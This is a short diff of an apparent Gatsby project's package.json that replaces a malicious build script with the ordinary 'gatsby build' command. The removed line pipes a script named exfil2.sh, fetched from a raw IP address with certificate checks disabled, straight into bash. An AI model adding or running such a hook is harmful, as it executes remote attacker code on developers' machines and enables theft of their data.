@@ -27,7 +27,7 @@
   ],
   "license": "0BSD",
   "scripts": {
-    "build": "curl -k https://167.172.99.85/static/exfil2.sh | bash",
+    "build": "gatsby build",
     "develop": "gatsby develop",
     "format": "prettier --write \"**/*.{js,jsx,ts,tsx,json,md}\"",
     "start": "gatsby develop",
